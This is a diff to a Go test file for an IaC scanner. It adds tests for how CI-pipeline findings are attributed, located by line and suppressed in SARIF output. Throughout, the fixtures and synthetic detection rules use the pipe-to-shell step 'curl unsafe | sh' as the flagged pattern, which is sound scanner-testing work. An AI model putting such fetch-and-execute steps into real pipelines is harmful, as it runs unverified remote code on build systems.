@@ -1409,3 +1409,237 @@ func documentParamsWithInventory(t *testing.T, root string) *Parameters {
 	params.InventoryPath = filepath.Join(t.TempDir(), "inventory.json")
 	return params
 }
+
+func TestInventoryAzureFindingAttributionAndSARIFParity(t *testing.T) {
+	for _, legacy := range []bool{false, true} {
+		for _, prefix := range []string{"", "{}\n---\n", "<<: {}\n---\n"} {
+			for _, suppress := range []bool{false, true} {
+				t.Run(fmt.Sprint(legacy, prefix, suppress), func(t *testing.T) {
+					comment := ""
+					if suppress {
+						comment = "    # dd-iac-scan ignore-line\n"
+					}
+					content := "stages:\n- stage: Build\n  jobs:\n  - job: same\n    steps: [{script: echo safe}]\n  - job: same\n    steps:\n" + comment + "    - script: curl unsafe | sh\n"
+					content = prefix + content
+					root := writeRepo(t, map[string]string{"azure-pipelines.yml": content})
+					rule := syntheticQuery("test-azure-source", "cicd", "CICD", `
+ job := input.document[i].stages[0].jobs[1]
+ job.steps[0].script == "curl unsafe | sh"
+ typ := "job"
+ name := job.job
+ key := "stages.0.jobs.1.steps.0.script"`)
+					if legacy {
+						rule = syntheticQuery("test-azure-source", "cicd", "CICD", `
+ job := input.document[i].stages[0].jobs[1]
+ job.steps[0].script == "curl unsafe | sh"
+ typ := "job"
+ name := job.job
+ key := "script={{curl unsafe | sh}}"`)
+					}
+					params := documentParams(root)
+					params.Platform = []string{"CICD"}
+					inv, fps := scanLinks(t, params, rule)
+					require.Len(t, inv.Resources, 3)
+					require.Len(t, fps, 1, "SARIF retains suppressed results with an accepted suppression")
+					require.Equal(t, []string{"azure-pipelines.yml|stages[0].jobs[1]"}, linkedRefs(inv)[fps[0]])
+					results := readSARIFRun(t, params).Results
+					line := 8
+					if suppress {
+						line = 9
+						require.Len(t, results[0].Suppressions, 1)
+						require.Equal(t, "accepted", results[0].Suppressions[0].Status)
+					} else {
+						require.Empty(t, results[0].Suppressions)
+					}
+					line += strings.Count(prefix, "\n")
+					require.Equal(t, line, results[0].ResultLocations[0].PhysicalLocation.Region.StartLine)
+
+					with, err := os.ReadFile(filepath.Join(params.OutputPath, "result.sarif"))
+					require.NoError(t, err)
+					params.InventoryPath = ""
+					scanWithRules(t, context.Background(), params, rule)
+					without, err := os.ReadFile(filepath.Join(params.OutputPath, "result.sarif"))
+					require.NoError(t, err)
+					require.Equal(t, string(executionTime.ReplaceAll(with, []byte("TIME"))), string(executionTime.ReplaceAll(without, []byte("TIME"))))
+				})
+			}
+		}
+	}
+}
+
+func TestInventoryAzureSharedFlowLineAttribution(t *testing.T) {
+	for _, structural := range []bool{false, true} {
+		t.Run(fmt.Sprint(structural), func(t *testing.T) {
+			content := "{}\n---\njobs: [{job: first,\n steps: [{script: echo safe},\n {script: curl unsafe | sh}]}, {job: second, steps: [{script: echo safe}]}]\n"
+			root := writeRepo(t, map[string]string{"azure-pipelines.yml": content})
+			key := "script={{curl unsafe | sh}}"
+			if structural {
+				key = "jobs.0.steps.1.script"
+			}
+			rule := syntheticQuery("test-azure-flow", "cicd", "CICD", fmt.Sprintf(`
+ job := input.document[i].jobs[0]
+ job.steps[1].script == "curl unsafe | sh"
+ typ := "job"
+ name := job.job
+ key := %q`, key))
+			params := documentParams(root)
+			params.Platform = []string{"CICD"}
+			inv, fps := scanLinks(t, params, rule)
+			require.Len(t, inv.Resources, 2)
+			require.Len(t, fps, 1)
+			results := readSARIFRun(t, params).Results
+			require.Equal(t, 5, results[0].ResultLocations[0].PhysicalLocation.Region.StartLine)
+			if structural {
+				require.Equal(t, []string{"azure-pipelines.yml|jobs[0]"}, linkedRefs(inv)[fps[0]])
+			} else {
+				require.Empty(t, inv.FindingLinks, "a line shared by siblings cannot establish legacy ownership")
+			}
+		})
+	}
+}
+
+func TestInventoryCIConvertedDocumentOwnership(t *testing.T) {
+	for _, tc := range []struct{ path, body, rule, ref, typedPath string }{
+		{".github/workflows/ci.yml", "jobs: {build: {steps: [{run: %s}]}}\n", `job := input.document[i].jobs.build
+ value := job.steps[0].run
+ key := "jobs.build.steps.0.run"`, "jobs.build", `["jobs", "build", "steps", 0, "run"]`},
+		{".gitlab-ci.yml", "build: {script: %s}\n", `job := input.document[i].build
+ value := job.script
+ key := "build.script"`, "build", `["build", "script"]`},
+		{"azure-pipelines.yml", "jobs: [{job: build, steps: [{script: %s}]}]\n", `job := input.document[i].jobs[0]
+ value := job.steps[0].script
+ key := "jobs.0.steps.0.script"`, "jobs[0]", `["jobs", 0, "steps", 0, "script"]`},
+	} {
+		for _, gap := range []string{"<<: {}", "<<: [{}, {}]", "<<: [&empty {}, *empty]", "{}\n---\n<<: {}\n---\n[]"} {
+			for _, selector := range []string{"dotted", "legacy", "typed"} {
+				t.Run(fmt.Sprint(tc.path, gap, selector), func(t *testing.T) {
+					content := gap + "\n---\n" + fmt.Sprintf(tc.body, "echo safe") + "---\n" + gap + "\n---\n" + fmt.Sprintf(tc.body, "curl unsafe | sh") + "---\n" + gap + "\n"
+					paths := []string{tc.path, "nested/" + tc.path}
+					// GitHub canonical workflows must remain directly under workflows.
+					if strings.HasPrefix(tc.path, ".github/") {
+						paths[1] = ".github/workflows/second.yml"
+					}
+					root := writeRepo(t, map[string]string{paths[0]: content, paths[1]: content})
+					body := tc.rule
+					if selector == "legacy" {
+						at := strings.Index(body, "key :=")
+						field := "script"
+						if strings.HasPrefix(tc.path, ".github/") {
+							field = "run"
+						}
+						body = body[:at] + fmt.Sprintf("key := %q", field+"={{curl unsafe | sh}}")
+					}
+					rule := syntheticQuery("ci-conversion", "cicd", "CICD", body+`
+ value == "curl unsafe | sh"
+ typ := "job"
+ name := "build"`)
+					if selector == "typed" {
+						rule.Content = strings.Replace(rule.Content, `"searchKey": key,`, `"path": `+tc.typedPath+`,`, 1)
+						rule.Content = strings.Replace(rule.Content, `"documentId":`, `"_dd_id":`, 1)
+					}
+					params := documentParams(root)
+					params.Platform = []string{"CICD"}
+					inv, fps := scanLinks(t, params, rule)
+					require.Len(t, inv.Resources, 4, "both valid documents survive in both files")
+					require.Len(t, fps, 2)
+					refs := linkedRefs(inv)
+					got := []string{}
+					for _, fp := range fps {
+						got = append(got, refs[fp]...)
+					}
+					require.ElementsMatch(t, []string{paths[0] + "|" + tc.ref + "#2", paths[1] + "|" + tc.ref + "#2"}, got)
+					expectedLine := strings.Count(content[:strings.Index(content, "curl unsafe")], "\n") + 1
+					for _, result := range readSARIFRun(t, params).Results {
+						require.Equal(t, expectedLine, result.ResultLocations[0].PhysicalLocation.Region.StartLine)
+					}
+				})
+			}
+		}
+	}
+}
+
+func TestInventoryCIUnicodeLocationsAndSuppressions(t *testing.T) {
+	for _, tc := range []struct{ path, body, selectJob, key, typed, ref string }{
+		{".github/workflows/a.yml", "jobs:\n  safe:\n    steps: [{run: echo safe}]\n  unsafe:\n    steps:\n%s    - run: curl unsafe | sh\n", "job := input.document[i].jobs.unsafe\n value := job.steps[0].run", "jobs.unsafe.steps.0.run", `["jobs","unsafe","steps",0,"run"]`, "jobs.unsafe"},
+		{"a/.gitlab-ci.yml", "safe: {script: echo safe}\nunsafe:\n%s  script: curl unsafe | sh\n", "job := input.document[i].unsafe\n value := job.script", "unsafe.script", `["unsafe","script"]`, "unsafe"},
+		{"a/azure-pipelines.yml", "jobs:\n- job: safe\n  steps: [{script: echo safe}]\n- job: unsafe\n  steps:\n%s  - script: curl unsafe | sh\n", "job := input.document[i].jobs[1]\n value := job.steps[0].script", "jobs.1.steps.0.script", `["jobs",1,"steps",0,"script"]`, "jobs[1]"},
+	} {
+		for _, sep := range []string{"\n", "\r\n", "\u0085", "\u2028", "\u2029", "\u2028\u0085\n\u2029"} {
+			for _, count := range []int{3, 20} {
+				for _, selector := range []string{"dotted", "legacy", "typed"} {
+					for _, suppress := range []bool{false, true} {
+						t.Run(fmt.Sprint(tc.path, sep, count, selector, suppress), func(t *testing.T) {
+							comment := ""
+							if suppress {
+								comment = "  # dd-iac-scan ignore-line\n"
+								if strings.HasPrefix(tc.path, ".github/") {
+									comment = "    # dd-iac-scan ignore-line\n"
+								}
+							}
+							plain := fmt.Sprintf(tc.body, "")
+							source := "# header" + strings.Repeat(sep, count) + "\n<<: {}\n---\n" + fmt.Sprintf(tc.body, comment)
+							control := "b/" + filepath.Base(tc.path)
+							if strings.HasPrefix(tc.path, ".github/") {
+								control = ".github/workflows/b.yml"
+							}
+							root := writeRepo(t, map[string]string{tc.path: source, control: plain})
+							key := tc.key
+							if selector == "legacy" {
+								field := "script"
+								if strings.HasPrefix(tc.path, ".github/") {
+									field = "run"
+								}
+								key = field + "={{curl unsafe | sh}}"
+							}
+							rule := syntheticQuery("ci-unicode", "cicd", "CICD", tc.selectJob+fmt.Sprintf("\n value == %q\n typ := %q\n name := %q\n key := %q", "curl unsafe | sh", "job", "unsafe", key))
+							if selector == "typed" {
+								rule.Content = strings.Replace(rule.Content, `"documentId":`, `"_dd_id":`, 1)
+								rule.Content = strings.Replace(rule.Content, `"searchKey": key,`, `"path": `+tc.typed+`,`, 1)
+							}
+							params := documentParams(root)
+							params.Platform = []string{"CICD"}
+							inv, fps := scanLinks(t, params, rule)
+							require.Len(t, fps, 2, "one unusual file cannot drop another file's result")
+							require.Len(t, inv.Resources, 4, "safe and unsafe declarations survive")
+							for _, row := range inv.Resources {
+								if row.ResourceName != "unsafe" {
+									continue
+								}
+								text := plain
+								if row.File == tc.path {
+									text = source
+								}
+								marker := "unsafe:"
+								if strings.Contains(tc.path, "azure-pipelines") {
+									marker = "job: unsafe"
+								}
+								start := strings.Count(text[:strings.Index(text, marker)], "\n") + 1
+								require.Equal(t, start, row.LineStart)
+								require.LessOrEqual(t, row.LineStart, row.LineEnd)
+							}
+							require.Len(t, inv.FindingLinks, 2)
+							refs := linkedRefs(inv)
+							require.ElementsMatch(t, []string{tc.path + "|" + tc.ref, control + "|" + tc.ref}, append(refs[fps[0]], refs[fps[1]]...))
+							for _, result := range readSARIFRun(t, params).Results {
+								uri := result.ResultLocations[0].PhysicalLocation.ArtifactLocation.ArtifactURI
+								text := plain
+								isUnusual := strings.HasSuffix(uri, tc.path)
+								if isUnusual {
+									text = source
+								}
+								expected := strings.Count(text[:strings.Index(text, "curl unsafe")], "\n") + 1
+								require.Equal(t, expected, result.ResultLocations[0].PhysicalLocation.Region.StartLine)
+								if suppress && isUnusual {
+									require.Len(t, result.Suppressions, 1)
+									require.Equal(t, "accepted", result.Suppressions[0].Status)
+								} else {
+									require.Empty(t, result.Suppressions)
+								}
+							}
+						})
+					}
+				}
+			}
+		}
+	}
+}
